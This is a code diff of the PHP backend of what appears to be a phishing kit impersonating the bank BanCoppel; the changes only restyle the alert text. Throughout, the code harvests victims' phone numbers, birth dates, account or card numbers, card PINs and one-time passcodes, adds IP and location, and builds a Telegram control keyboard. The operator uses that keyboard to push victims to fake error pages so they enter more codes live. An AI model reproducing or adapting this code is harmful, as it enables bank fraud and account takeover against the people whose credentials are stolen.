@@ -80,10 +80,10 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['cuenta']  = $cuenta;
 
     $form_origen = "index-error.php";
-    $message .= "💣BanCoppel Registro-Reintento💣\n\n";
-    $message .= "📱 Celular: `{$tel}`\n";
-    $message .= "🎂 Nacimiento: `{$fecha}`\n";
-    $message .= "💳 Cliente/Cuenta/Tarjeta: `{$cuenta}`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖫𝗈𝗀-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈⌝🪄\n\n";
+    $message .= "📱⁞➢ 𝖢𝖾𝗅𝗎𝗅𝖺𝗋: `{$tel}`\n";
+    $message .= "🎂⁞➢ 𝖭𝖺𝖼𝗂𝗆𝗂𝖾𝗇𝗍𝗈: `{$fecha}`\n";
+    $message .= "💳⁞➢ 𝖢𝗅𝗂𝖾𝗇𝗍𝖾-𝖢𝗎𝖾𝗇𝗍𝖺-𝖳𝖺𝗋𝗃𝖾𝗍𝖺: `{$cuenta}`\n";
 
 /* ---------- 3) card.php ---------- */
 } elseif (isset($_POST['digitos'], $_POST['nip'])) {
@@ -98,10 +98,10 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['nip']     = $nip;
 
     $form_origen = "card.php";
-    $message .= "💣BanCoppel Tarjeta💣\n\n";
-    $message .= "🔢 Últimos 2 dígitos: `{$digitos}`\n";
-    $message .= "🔐 NIP: `{$nip}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖢𝖺𝗋𝖽⌝🪄\n\n";
+    $message .= "🔢⁞➢ 𝖴𝗅𝗍𝗂𝗆𝗈𝗌 2 𝖽𝗂𝗀𝗂𝗍𝗈𝗌: `{$digitos}`\n";
+    $message .= "🔐⁞➢ 𝖭𝖨𝖯: `{$nip}`\n\n";
+    $message .= "👤⁞➢ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
 /* ---------- 4) card-error.php ---------- */
 } elseif (isset($_POST['digitos2'], $_POST['nip2'])) {
@@ -116,10 +116,10 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['nip']     = $nip;
 
     $form_origen = "card-error.php";
-    $message .= "💣BanCoppel Tarjeta-Reintento💣\n\n";
-    $message .= "🔢 Últimos 2 dígitos: `{$digitos}`\n";
-    $message .= "🔐 NIP: `{$nip}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖢𝖺𝗋𝖽-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈⌝🪄\n\n";
+    $message .= "🔢⁞➢ 𝖴𝗅𝗍𝗂𝗆𝗈𝗌 2 𝖽𝗂𝗀𝗂𝗍𝗈𝗌: `{$digitos}`\n";
+    $message .= "🔐⁞➢ 𝖭𝖨𝖯: `{$nip}`\n\n";
+    $message .= "👤⁞➢ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
 /* ---------- 5) otp.php ---------- */
 } elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', post('cod'))) {
@@ -128,14 +128,14 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['otps'][] = $cod;
 
     $form_origen = "otp.php";
-    $message .= "💣OTP BanCoppel💣\n\n";
-    $message .= "📟 Código: `{$cod}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖮𝖳𝖯⌝🪄\n\n";
+    $message .= "📟⁞➢ 𝖢𝗈𝖽𝗂𝗀𝗈: `{$cod}`\n\n";
+    $message .= "👤⁞➢ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
     if (!empty($_SESSION['nip'])) {
-        $message .= "🔐 NIP: `" . $_SESSION['nip'] . "`\n";
+        $message .= "🔐⁞➢ 𝖭𝖨𝖯: `" . $_SESSION['nip'] . "`\n";
     }
     if (count($_SESSION['otps']) > 1) {
-        $message .= "🔁 Intentos: `" . implode(' / ', $_SESSION['otps']) . "`\n";
+        $message .= "🔁⁞➢ 𝖨𝗇𝗍𝖾𝗇𝗍𝗈𝗌: `" . implode(' / ', $_SESSION['otps']) . "`\n";
     }
 
 /* ---------- 6) otp-error.php ---------- */
@@ -145,14 +145,14 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['otps'][] = $cod;
 
     $form_origen = "otp-error.php";
-    $message .= "💣OTP BanCoppel-Reintento💣\n\n";
-    $message .= "📟 Código: `{$cod}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖮𝖳𝖯-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈⌝🪄\n\n";
+    $message .= "📟⁞➢ 𝖢𝗈𝖽𝗂𝗀𝗈: `{$cod}`\n\n";
+    $message .= "👤⁞➢ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
     if (!empty($_SESSION['nip'])) {
-        $message .= "🔐 NIP: `" . $_SESSION['nip'] . "`\n";
+        $message .= "🔐⁞➢ 𝖭𝖨𝖯: `" . $_SESSION['nip'] . "`\n";
     }
     if (count($_SESSION['otps']) > 1) {
-        $message .= "🔁 Intentos: `" . implode(' / ', $_SESSION['otps']) . "`\n";
+        $message .= "🔁⁞➢ 𝖨𝗇𝗍𝖾𝗇𝗍𝗈𝗌: `" . implode(' / ', $_SESSION['otps']) . "`\n";
     }
 
 } else {
@@ -161,8 +161,8 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
 }
 
 // Geo info
-$message .= "\n🌎 Ubicación: {$cc} - {$region} - {$city}\n";
-$message .= "🌐 IP: {$ip}\n";
+$message .= "\n🌎⁞➢ 𝖴𝖻𝗂𝖼𝖺𝖼𝗂𝗈𝗇: {$cc} - {$region} - {$city}\n";
+$message .= "🌐⁞➢ 𝖨𝖯: {$ip}\n";
 
 // Guardar estado
 $request_id = session_id();
@@ -186,13 +186,13 @@ file_put_contents($data_file, json_encode([
 // Telegram keyboard
 $keyboard = [
     'inline_keyboard' => [
-        [['text' => '✅ Index', 'callback_data' => "redir:$request_id:index.php"],
-         ['text' => '❌ Index Error', 'callback_data' => "redir:$request_id:index-error.php"]],
-        [['text' => '💳 Tarjeta', 'callback_data' => "redir:$request_id:card.php"],
-         ['text' => '❌ Tarjeta Error', 'callback_data' => "redir:$request_id:card-error.php"]],
-        [['text' => '✅ OTP', 'callback_data' => "redir:$request_id:otp.php"],
-         ['text' => '❌ OTP Error', 'callback_data' => "redir:$request_id:otp-error.php"]],
-        [['text' => '✅ Finalizar', 'callback_data' => "redir:$request_id:finalizar.php"]]
+        [['text' => '⌜🍀𝖨𝗇𝖽𝖾𝗑🍀⌟', 'callback_data' => "redir:$request_id:index.php"],
+         ['text' => '⌜⛔𝖨𝗇𝖽𝖾𝗑-𝖤𝗋𝗋𝗈𝗋⛔⌟', 'callback_data' => "redir:$request_id:index-error.php"]],
+        [['text' => '⌜🍀𝖢𝖺𝗋𝖽🍀⌟', 'callback_data' => "redir:$request_id:card.php"],
+         ['text' => '⌜⛔𝖢𝖺𝗋𝖽-𝖤𝗋𝗋𝗈𝗋⛔⌟', 'callback_data' => "redir:$request_id:card-error.php"]],
+        [['text' => '⌜🍀𝖮𝖳𝖯🍀⌟', 'callback_data' => "redir:$request_id:otp.php"],
+         ['text' => '⌜⛔𝖮𝖳𝖯-𝖤𝗋𝗋𝗈𝗋⛔⌟', 'callback_data' => "redir:$request_id:otp-error.php"]],
+        [['text' => '⌜🏁𝖥𝗂𝗇𝖺𝗅𝗂𝗓𝖺𝗋🏁⌟', 'callback_data' => "redir:$request_id:finalizar.php"]]
     ]
 ];
 
